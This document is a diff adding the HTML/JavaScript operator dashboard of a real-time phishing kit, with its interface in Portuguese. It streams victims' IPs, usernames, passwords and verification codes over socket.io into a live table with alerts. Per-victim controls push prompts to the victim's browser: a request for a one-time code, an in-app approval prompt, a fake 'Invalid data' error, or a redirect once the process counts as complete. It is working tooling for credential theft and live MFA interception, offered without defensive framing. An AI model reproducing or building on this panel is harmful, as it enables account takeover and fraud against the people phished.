@@ -1,0 +1,760 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+<meta charset="UTF-8">
+<title>PHP CODER - Dashboard</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+
+body{
+    background:#050607;
+    color:#e5e7eb;
+    font-family:'Segoe UI',sans-serif;
+}
+
+.top{
+    height:70px;
+    background:#0d0f14;
+    border-bottom:1px solid #1f232e;
+    display:flex;
+    align-items:center;
+    justify-content:space-between;
+    padding:0 25px;
+}
+
+.top b{
+    font-size:18px;
+    letter-spacing:4px;
+}
+
+.actions button{
+    background:#11141c;
+    border:1px solid #2a2f3a;
+    color:#aaa;
+    padding:10px 16px;
+    margin-left:8px;
+    cursor:pointer;
+}
+
+.actions .btn-clear{
+    background:#dc2626;
+    border:1px solid #ef4444;
+    color:#fff;
+}
+
+.container{
+    max-width:1500px;
+    margin:25px auto;
+    padding:0 20px;
+}
+
+.cards{
+    display:grid;
+    grid-template-columns:repeat(2,1fr);
+    gap:15px;
+}
+
+.card{
+    background:#0d0f14;
+    border:1px solid #1f232e;
+    padding:25px;
+    text-align:center;
+}
+
+.card h2{font-size:32px}
+
+.card span{
+    color:#777;
+    font-size:12px;
+    letter-spacing:3px;
+}
+
+.input-link{
+    background:#050607;
+    border:1px solid #2a2f3a;
+    color:#ccc;
+    padding:10px 12px;
+    width:220px;
+    outline:none;
+    font-size:12px;
+    margin-right:10px;
+}
+
+.table-wrap{
+    margin-top:25px;
+    border:1px solid #1f232e;
+    background:#0d0f14;
+    overflow-x:auto;
+}
+
+table{
+    width:100%;
+    border-collapse:collapse;
+    min-width:1450px;
+}
+
+thead{background:#080a0f}
+
+th{
+    padding:14px;
+    font-size:12px;
+    letter-spacing:3px;
+    color:#777;
+    text-align:left;
+}
+
+td{
+    padding:14px;
+    border-top:1px solid #1a1e28;
+    font-size:13px;
+}
+
+tr:hover{background:#10131a}
+
+.highlight{
+    animation:piscar 1.4s ease;
+}
+
+@keyframes piscar{
+    0%{background:rgba(0,255,136,.25)}
+    100%{background:transparent}
+}
+
+.online{color:#00ff88;font-weight:bold}
+.offline{color:#777}
+
+.copy{
+    cursor:pointer;
+    font-weight:bold;
+    max-width:170px;
+    overflow:hidden;
+    white-space:nowrap;
+    text-overflow:ellipsis;
+}
+
+.usuario{color:#00ff88}
+.idade{color:#facc15}
+.codigo{color:#38bdf8}
+.resposta{color:#a78bfa;font-weight:bold}
+.estado{color:#f59e0b;font-weight:bold}
+
+.copy:hover{text-decoration:underline}
+
+.cmd-btn{
+    border:none;
+    padding:7px 10px;
+    font-size:12px;
+    cursor:pointer;
+    margin:2px;
+}
+
+.blue{background:#0067d8;color:white}
+.green{background:#16a34a;color:white}
+.red{background:#dc2626;color:white}
+.gray{background:#374151;color:white}
+.yellow{background:#f59e0b;color:#111}
+.purple{background:#7c3aed;color:white}
+
+.modal{
+    position:fixed;
+    inset:0;
+    background:rgba(0,0,0,.65);
+    display:none;
+    align-items:center;
+    justify-content:center;
+    z-index:9999;
+    padding:20px;
+}
+
+.modal-box{
+    width:100%;
+    max-width:460px;
+    background:#0d0f14;
+    border:1px solid #1f232e;
+    padding:25px;
+    color:#fff;
+}
+
+.modal-box h3{margin-bottom:18px}
+
+.modal-box label{
+    display:block;
+    margin-top:15px;
+    margin-bottom:8px;
+    color:#aaa;
+    font-size:13px;
+}
+
+.modal-box input,
+.modal-box select{
+    width:100%;
+    padding:12px;
+    background:#050607;
+    border:1px solid #2a2f3a;
+    color:#fff;
+    outline:none;
+}
+
+.modal-actions{
+    display:flex;
+    gap:10px;
+    margin-top:20px;
+}
+
+.modal-actions button{
+    flex:1;
+    padding:12px;
+    border:none;
+    cursor:pointer;
+}
+
+.copy-toast{
+    position:fixed;
+    bottom:20px;
+    right:20px;
+    background:#16a34a;
+    color:#fff;
+    padding:12px 18px;
+    font-size:13px;
+    display:none;
+    z-index:99999;
+}
+
+@media(max-width:700px){
+    .cards{grid-template-columns:1fr}
+
+    .top{
+        height:auto;
+        flex-direction:column;
+        gap:12px;
+        padding:18px;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<div class="top">
+    <b>PHP CODER</b>
+
+    <div class="actions">
+
+    <input
+        type="text"
+        id="linkRedirect"
+        placeholder="https://seu-link.com"
+        class="input-link"
+    >
+
+    <button onclick="location.reload()">Atualizar</button>
+
+    <button id="limpar" class="btn-clear">
+        🗑️ Limpar
+    </button>
+
+    <button onclick="window.location.href='/logout'">
+        Sair
+    </button>
+
+</div>
+</div>
+
+<div class="container">
+
+    <div class="cards">
+        <div class="card">
+            <h2 id="total">0</h2>
+            <span>TOTAL ACESSOS</span>
+        </div>
+
+        <div class="card">
+            <h2 id="online">0</h2>
+            <span>TOTAL ONLINE</span>
+        </div>
+    </div>
+
+    <div class="table-wrap">
+        <table>
+            <thead>
+                <tr>
+                    <th>STATUS</th>
+                    <th>IP</th>
+                    <th>🌍</th>
+                    <th>USUÁRIO</th>
+                    <th>SENHA</th>
+                    <th>CÓDIGO</th>
+                    <th>RESPOSTA</th>
+                    <th>ESTADO</th>
+                    <th>DATA/HORA</th>
+                    <th>AÇÕES</th>
+                </tr>
+            </thead>
+            <tbody id="lista"></tbody>
+        </table>
+    </div>
+
+</div>
+
+<div class="modal" id="modalComando">
+    <div class="modal-box">
+        <h3>Enviar comando</h3>
+
+        <label>Tipo de comando</label>
+        <select id="tipoComando">
+            <option value="texto">Confirmar Email</option>
+            <option value="codigo">Pedir código</option>
+            <option value="confirmacao">Clicar App</option>
+        </select>
+
+        <label>Mensagem exibida ao usuário</label>
+        <input type="text" id="mensagemComando" placeholder="Digite a mensagem">
+
+        <div class="modal-actions">
+            <button class="green" id="btnEnviarComando">Enviar</button>
+            <button class="gray" id="btnFecharComando">Cancelar</button>
+        </div>
+    </div>
+</div>
+
+<div class="modal" id="modalVerificacao">
+    <div class="modal-box">
+        <h3>Abrir verificação</h3>
+
+        <label>Texto exibido no botão da página</label>
+        <input type="text" id="mensagemVerificacao" placeholder="Envie uma confirmação para">
+
+        <div class="modal-actions">
+            <button class="purple" id="btnEnviarVerificacao">Abrir</button>
+            <button class="gray" id="btnFecharVerificacao">Cancelar</button>
+        </div>
+    </div>
+</div>
+
+<div class="modal" id="modalErro">
+    <div class="modal-box">
+        <h3>Enviar erro</h3>
+
+        <label>Mensagem de erro ao usuário</label>
+        <input type="text" id="mensagemErro" value="Invalid data. Please try again.">
+
+        <div class="modal-actions">
+            <button class="yellow" id="btnEnviarErro">Enviar erro</button>
+            <button class="gray" id="btnFecharErro">Cancelar</button>
+        </div>
+    </div>
+</div>
+
+<div class="copy-toast" id="toast">Copiado!</div>
+
+<audio id="som">
+    <source src="https://actions.google.com/sounds/v1/cartoon/pop.ogg">
+</audio>
+
+<script src="/socket.io/socket.io.js"></script>
+
+<script>
+const socket = io();
+
+socket.on("connect", () => {
+    socket.emit("auth", "secure-token");
+});
+
+let acessos = [];
+let socketAlvoComando = null;
+let socketAlvoErro = null;
+let socketAlvoVerificacao = null;
+
+if("Notification" in window && Notification.permission === "default"){
+    Notification.requestPermission();
+}
+
+const modalComando = document.getElementById("modalComando");
+const modalErro = document.getElementById("modalErro");
+const modalVerificacao = document.getElementById("modalVerificacao");
+
+const tipoComando = document.getElementById("tipoComando");
+const mensagemComando = document.getElementById("mensagemComando");
+const mensagemErro = document.getElementById("mensagemErro");
+const mensagemVerificacao = document.getElementById("mensagemVerificacao");
+
+function abrirComando(socketId){
+    socketAlvoComando = socketId;
+    tipoComando.value = "texto";
+    mensagemComando.value = "";
+    modalComando.style.display = "flex";
+    setTimeout(() => mensagemComando.focus(), 100);
+}
+
+function fecharComando(){
+    modalComando.style.display = "none";
+    socketAlvoComando = null;
+}
+
+function abrirVerificacao(socketId){
+    socketAlvoVerificacao = socketId;
+    mensagemVerificacao.value = "Envie uma confirmação para";
+    modalVerificacao.style.display = "flex";
+    setTimeout(() => mensagemVerificacao.focus(), 100);
+}
+
+function fecharVerificacao(){
+    modalVerificacao.style.display = "none";
+    socketAlvoVerificacao = null;
+}
+
+function abrirErro(socketId){
+    socketAlvoErro = socketId;
+    mensagemErro.value = "Invalid data. Please try again.";
+    modalErro.style.display = "flex";
+    setTimeout(() => mensagemErro.focus(), 100);
+}
+
+function fecharErro(){
+    modalErro.style.display = "none";
+    socketAlvoErro = null;
+}
+
+document.getElementById("btnFecharComando").onclick = fecharComando;
+document.getElementById("btnFecharErro").onclick = fecharErro;
+document.getElementById("btnFecharVerificacao").onclick = fecharVerificacao;
+
+document.getElementById("btnEnviarComando").onclick = () => {
+    if(!socketAlvoComando) return;
+
+    const tipo = tipoComando.value;
+    const mensagem = mensagemComando.value.trim() || "Please provide the requested information.";
+
+    socket.emit("enviar_comando", {
+        socketId: socketAlvoComando,
+        tipo,
+        mensagem
+    });
+
+    fecharComando();
+};
+
+document.getElementById("btnEnviarVerificacao").onclick = () => {
+    if(!socketAlvoVerificacao) return;
+
+    const mensagem = mensagemVerificacao.value.trim() || "Envie uma confirmação para";
+
+    socket.emit("abrir_verificacao", {
+        socketId: socketAlvoVerificacao,
+        mensagem
+    });
+
+    fecharVerificacao();
+};
+
+document.getElementById("btnEnviarErro").onclick = () => {
+    if(!socketAlvoErro) return;
+
+    const mensagem = mensagemErro.value.trim() || "Invalid data. Please try again.";
+
+    socket.emit("enviar_erro", {
+        socketId: socketAlvoErro,
+        mensagem
+    });
+
+    fecharErro();
+};
+
+function enviarLiberacao(socketId){
+
+    const link = document.getElementById("linkRedirect").value.trim();
+
+    socket.emit("liberar_usuario", {
+        socketId,
+        mensagem: "Process completed successfully.",
+        redirect: link || ""
+    });
+}
+
+function removerAcesso(socketId){
+    if(confirm("Remover somente este acesso?")){
+        socket.emit("remover_acesso", { socketId });
+    }
+}
+
+function copiar(texto){
+    if(!texto) return;
+
+    if(navigator.clipboard && window.isSecureContext){
+        navigator.clipboard.writeText(texto).then(() => {
+            mostrarToast();
+        }).catch(() => {
+            copiarFallback(texto);
+        });
+    } else {
+        copiarFallback(texto);
+    }
+}
+
+function copiarFallback(texto){
+    const input = document.createElement("textarea");
+    input.value = texto;
+    input.style.position = "fixed";
+    input.style.left = "-9999px";
+    document.body.appendChild(input);
+    input.focus();
+    input.select();
+
+    try{
+        document.execCommand("copy");
+        mostrarToast();
+    }catch(e){
+        alert("Não foi possível copiar automaticamente.");
+    }
+
+    document.body.removeChild(input);
+}
+
+function mostrarToast(){
+    const toast = document.getElementById("toast");
+    toast.style.display = "block";
+    setTimeout(() => toast.style.display = "none", 1200);
+}
+
+function escaparJS(texto){
+    return String(texto || "")
+        .replace(/\\/g, "\\\\")
+        .replace(/'/g, "\\'")
+        .replace(/\n/g, "\\n")
+        .replace(/\r/g, "");
+}
+
+function mesmoCliente(a, data){
+    return (
+        (data.socketId && a.socketId === data.socketId) ||
+        (data.clientId && a.clientId === data.clientId)
+    );
+}
+
+function render(){
+    document.getElementById("total").innerText = acessos.length;
+    document.getElementById("online").innerText = acessos.filter(a => a.status === "online").length;
+
+    const lista = document.getElementById("lista");
+    lista.innerHTML = "";
+
+    if(acessos.length === 0){
+        lista.innerHTML = `
+            <tr>
+                <td colspan="10" style="text-align:center;color:#777;padding:30px;">
+                    Nenhum registro encontrado.
+                </td>
+            </tr>
+        `;
+        return;
+    }
+
+    acessos.forEach(a => {
+        const destaque = a.highlight ? "highlight" : "";
+        const status = a.status || "offline";
+
+        const usuario = a.usuario || "";
+        const idade = a.idade || "";
+        const codigo = a.codigo || "";
+        const resposta = a.resposta || "";
+
+        lista.innerHTML += `
+            <tr class="${destaque}">
+                <td class="${status}">${status}</td>
+                <td>${a.ip || "-"}</td>
+                <td>${a.bandeira || "🏳️"}</td>
+
+                <td class="copy usuario" title="Clique para copiar" onclick="copiar('${escaparJS(usuario)}')">
+                    ${usuario || "-"}
+                </td>
+
+                <td class="copy idade" title="Clique para copiar" onclick="copiar('${escaparJS(idade)}')">
+                    ${idade || "-"}
+                </td>
+
+                <td class="copy codigo" title="Clique para copiar" onclick="copiar('${escaparJS(codigo)}')">
+                    ${codigo || "-"}
+                </td>
+
+                <td class="copy resposta" title="Clique para copiar" onclick="copiar('${escaparJS(resposta)}')">
+                    ${resposta || "-"}
+                </td>
+
+                <td class="estado">${a.estado || "-"}</td>
+                <td>${a.data || "-"}</td>
+
+                <td>
+                    ${status === "online" ? `
+                        <button class="cmd-btn blue" onclick="abrirComando('${a.socketId}')">CMD</button>
+                        <button class="cmd-btn purple" onclick="abrirVerificacao('${a.socketId}')">VERIF</button>
+                        <button class="cmd-btn yellow" onclick="abrirErro('${a.socketId}')">ERRO</button>
+                        <button class="cmd-btn green" onclick="enviarLiberacao('${a.socketId}')">OK</button>
+                    ` : ""}
+                    <button class="cmd-btn red" onclick="removerAcesso('${a.socketId}')">X</button>
+                </td>
+            </tr>
+        `;
+    });
+}
+
+function destacar(socketId, clientId){
+    acessos.forEach(a => {
+        if(
+            (socketId && a.socketId === socketId) ||
+            (clientId && a.clientId === clientId)
+        ){
+            a.highlight = true;
+        }
+    });
+
+    render();
+
+    setTimeout(() => {
+        acessos.forEach(a => {
+            if(
+                (socketId && a.socketId === socketId) ||
+                (clientId && a.clientId === clientId)
+            ){
+                a.highlight = false;
+            }
+        });
+        render();
+    }, 1400);
+}
+
+function tocarSom(){
+    document.getElementById("som").play().catch(()=>{});
+}
+
+function push(titulo, corpo){
+    if("Notification" in window && Notification.permission === "granted"){
+        new Notification(titulo, { body: corpo || "" });
+    }
+}
+
+socket.on("historico_acessos", d => {
+    acessos = d || [];
+    render();
+});
+
+socket.on("novo_acesso", d => {
+    const existe = acessos.find(a =>
+        (d.clientId && a.clientId === d.clientId) ||
+        (d.socketId && a.socketId === d.socketId)
+    );
+
+    if(!existe){
+        acessos.unshift(d);
+    }
+
+    render();
+});
+
+socket.on("dado_atualizado", data => {
+    acessos.forEach(a => {
+        if(mesmoCliente(a, data)){
+            if(data.tipo === "usuario") a.usuario = data.valor;
+            if(data.tipo === "idade") a.idade = data.valor;
+            if(data.tipo === "codigo") a.codigo = data.valor;
+
+            if(data.usuario !== undefined) a.usuario = data.usuario || a.usuario;
+            if(data.idade !== undefined) a.idade = data.idade || a.idade;
+            if(data.codigo !== undefined) a.codigo = data.codigo || a.codigo;
+        }
+    });
+
+    destacar(data.socketId, data.clientId);
+    tocarSom();
+    push("Novo dado", data.valor);
+});
+
+socket.on("estado_atualizado", data => {
+    acessos.forEach(a => {
+        if(mesmoCliente(a, data)){
+            a.estado = data.estado;
+        }
+    });
+
+    destacar(data.socketId, data.clientId);
+});
+
+socket.on("resposta_recebida", data => {
+    acessos.forEach(a => {
+        if(mesmoCliente(a, data)){
+            a.resposta = data.resposta;
+            a.estado = data.estado || "Aguardando painel";
+        }
+    });
+
+    destacar(data.socketId, data.clientId);
+    tocarSom();
+    push("Resposta recebida", data.resposta);
+});
+
+socket.on("status_atualizado", data => {
+    acessos.forEach(a => {
+        if(mesmoCliente(a, data)){
+            a.socketId = data.socketId || a.socketId;
+            a.status = data.status;
+            a.estado = data.estado || a.estado || "Offline";
+        }
+    });
+
+    render();
+});
+
+socket.on("acesso_removido", data => {
+    acessos = acessos.filter(a =>
+        !(
+            (data.socketId && a.socketId === data.socketId) ||
+            (data.clientId && a.clientId === data.clientId)
+        )
+    );
+    render();
+});
+
+function enviarVerificacao(socketId){
+    const mensagem = prompt("Mensagem da verificação de teste:");
+
+    socket.emit("abrir_verificacao", {
+        socketId,
+        mensagem: mensagem || "Envie uma confirmação de teste para"
+    });
+}
+
+socket.on("acessos_limpos", () => {
+    acessos = [];
+    render();
+});
+
+document.getElementById("limpar").onclick = () => {
+    if(confirm("Limpar todos os acessos?")){
+        socket.emit("limpar_acessos");
+    }
+};
+
+const inputLink = document.getElementById("linkRedirect");
+
+const linkSalvo = localStorage.getItem("link_redirect");
+
+if(linkSalvo){
+    inputLink.value = linkSalvo;
+}
+
+inputLink.addEventListener("input", () => {
+    localStorage.setItem("link_redirect", inputLink.value);
+});
+
+inputLink.addEventListener("blur", () => {
+    const valor = inputLink.value.trim();
+
+    if(valor){
+        localStorage.setItem("link_redirect", valor);
+    }
+});
+</script>
+
+</body>
+</html>
